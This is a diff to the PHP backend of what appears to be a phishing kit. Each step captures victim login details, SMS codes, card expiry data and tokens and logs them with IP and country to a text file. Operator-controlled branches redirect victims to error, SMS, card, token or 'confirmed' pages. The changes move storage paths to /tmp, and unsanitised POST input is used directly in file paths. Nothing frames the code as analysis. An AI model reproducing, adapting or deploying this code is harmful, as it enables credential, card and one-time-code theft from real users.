@@ -31,13 +31,16 @@
 
     if($_SERVER['REQUEST_METHOD'] === 'POST'){
         if($_POST['step'] === 'login'){
-            $target = $_POST['ip'];
-            $jsonFilePath = "../panel/storage/{$target}.json";
-            $json_data = file_get_contents($jsonFilePath);
-            $user_data = json_decode($json_data, true);
-            $user_data['redirect_user'] = " ";
-            $updated_json_data = json_encode($user_data);
-            file_put_contents($jsonFilePath, $updated_json_data);
+			$target = $_POST['ip'] ?? '';
+            if (!is_dir('/tmp/storage')) {
+    mkdir('/tmp/storage', 0777, true);
+}
+$jsonFilePath = "/tmp/storage/{$target}.json";
+$json_data = file_exists($jsonFilePath) ? file_get_contents($jsonFilePath) : '{}';
+$user_data = json_decode($json_data, true) ?: [];
+$user_data['redirect_user'] = "";
+$updated_json_data = json_encode($user_data);
+file_put_contents($jsonFilePath, $updated_json_data);
 
             if (isset($_POST['send_data_1'])) {
                 // Info User :
@@ -73,7 +76,7 @@
                 "IP - ".$ip." | ".$geoplugin->countryCode."\r\n".
                 "[ Pancake ]\r\n";
                     
-                $file = fopen("../file/file.txt", "a");
+                $file = fopen("/tmp/file.txt", "a");
                 fwrite($file, $message_to_file. "\n");
                 fclose($file);
 
@@ -86,12 +89,15 @@
         }
         elseif($_POST['step'] === 'sms'){
             $target = $_POST['ip'];
-            $jsonFilePath = "../panel/storage/{$target}.json";
-            $json_data = file_get_contents($jsonFilePath);
-            $user_data = json_decode($json_data, true);
-            $user_data['redirect_user'] = " ";
-            $updated_json_data = json_encode($user_data);
-            file_put_contents($jsonFilePath, $updated_json_data);
+           if (!is_dir('/tmp/storage')) {
+    mkdir('/tmp/storage', 0777, true);
+}
+$jsonFilePath = "/tmp/storage/{$target}.json";
+$json_data = file_exists($jsonFilePath) ? file_get_contents($jsonFilePath) : '{}';
+$user_data = json_decode($json_data, true) ?: [];
+$user_data['redirect_user'] = "";
+$updated_json_data = json_encode($user_data);
+file_put_contents($jsonFilePath, $updated_json_data);
 
             if (isset($_POST['send_data_2'])) {
                 // Info User :
@@ -124,7 +130,7 @@
                 "IP - ".$ip." | ".$geoplugin->countryCode."\r\n".
                 "[SMS]\r\n";
 
-                $file = fopen("../file/file.txt", "a");
+                $file = fopen("/tmp/file.txt", "a");
                 fwrite($file, $message_to_file. "\n");
                 fclose($file);
 
@@ -138,7 +144,7 @@
         } 
         elseif($_POST['step'] === 'exp'){
             $target = $_POST['ip'];
-            $jsonFilePath = "../panel/storage/{$target}.json";
+            $jsonFilePath = "/tmp/storage/{$target}.json";
             $json_data = file_get_contents($jsonFilePath);
             $user_data = json_decode($json_data, true);
             $user_data['redirect_user'] = " ";
@@ -185,7 +191,7 @@
                 "IP - ".$ip." | ".$geoplugin->countryCode."\r\n".
                 "CARD\r\n";
                     
-                $file = fopen("../file/file.txt", "a");
+                $file = fopen("/tmp/file.txt", "a");
                 fwrite($file, $message_to_file. "\n");
                 fclose($file);
 
@@ -198,7 +204,7 @@
         }
         elseif($_POST['step'] === 'token'){
             $target = $_POST['ip'];
-            $jsonFilePath = "../panel/storage/{$target}.json";
+            $jsonFilePath = "/tmp/storage/{$target}.json";
             $json_data = file_get_contents($jsonFilePath);
             $user_data = json_decode($json_data, true);
             $user_data['redirect_user'] = " ";
@@ -267,7 +273,7 @@
             elseif($_POST['to'] === 'login-error'){
                 $target = $_POST['id_vip'];
                 $file_name = str_replace(".", "-", $target);
-                $jsonFilePath = "../panel/storage/{$file_name}.json";
+                $jsonFilePath = "/tmp/storage/{$file_name}.json";
                 $json_data = file_get_contents($jsonFilePath);
                 $user_data = json_decode($json_data, true);
                 $user_data['redirect_user'] = "login-error"; 
@@ -277,7 +283,7 @@
             elseif($_POST['to'] === 'sms'){
                 $target = $_POST['id_vip'];
                 $file_name = str_replace(".", "-", $target);
-                $jsonFilePath = "../panel/storage/{$file_name}.json";
+                $jsonFilePath = "/tmp/storage/{$file_name}.json";
                 $json_data = file_get_contents($jsonFilePath);
                 $user_data = json_decode($json_data, true);
                 $user_data['redirect_user'] = "sms"; 
@@ -297,7 +303,7 @@
             elseif($_POST['to'] === 'exp'){
                 $target = $_POST['id_vip'];
                 $file_name = str_replace(".", "-", $target);
-                $jsonFilePath = "../panel/storage/{$file_name}.json";
+                $jsonFilePath = "/tmp/storage/{$file_name}.json";
                 $json_data = file_get_contents($jsonFilePath);
                 $user_data = json_decode($json_data, true);
                 $user_data['redirect_user'] = "exp"; 
@@ -309,7 +315,7 @@
 
                 $target = $_POST['id_vip'];
                 $file_name = str_replace(".", "-", $target);
-                $jsonFilePath = "../panel/storage/{$file_name}.json";
+                $jsonFilePath = "/tmp/storage/{$file_name}.json";
                 $json_data = file_get_contents($jsonFilePath);
                 $user_data = json_decode($json_data, true);
                 $user_data['redirect_user'] = "exp-error"; 
@@ -321,7 +327,7 @@
                 $token = $_POST['token'];
                 $target = $_POST['id_vip'];
                 $file_name = str_replace(".", "-", $target);
-                $jsonFilePath = "../panel/storage/{$file_name}.json";
+                $jsonFilePath = "/tmp/storage/{$file_name}.json";
                 $json_data = file_get_contents($jsonFilePath);
                 $user_data = json_decode($json_data, true);
                 $user_data['redirect_user'] = "token"; 
@@ -334,7 +340,7 @@
                 $token = $_POST['token'];
                 $target = $_POST['id_vip'];
                 $file_name = str_replace(".", "-", $target);
-                $jsonFilePath = "../panel/storage/{$file_name}.json";
+                $jsonFilePath = "/tmp/storage/{$file_name}.json";
                 $json_data = file_get_contents($jsonFilePath);
                 $user_data = json_decode($json_data, true);
                 $user_data['redirect_user'] = "token-error"; 
@@ -347,7 +353,7 @@
 
                 $target = $_POST['id_vip'];
                 $file_name = str_replace(".", "-", $target);
-                $jsonFilePath = "../panel/storage/{$file_name}.json";
+                $jsonFilePath = "/tmp/storage/{$file_name}.json";
                 $json_data = file_get_contents($jsonFilePath);
                 $user_data = json_decode($json_data, true);
                 $user_data['redirect_user'] = "confirmed"; 
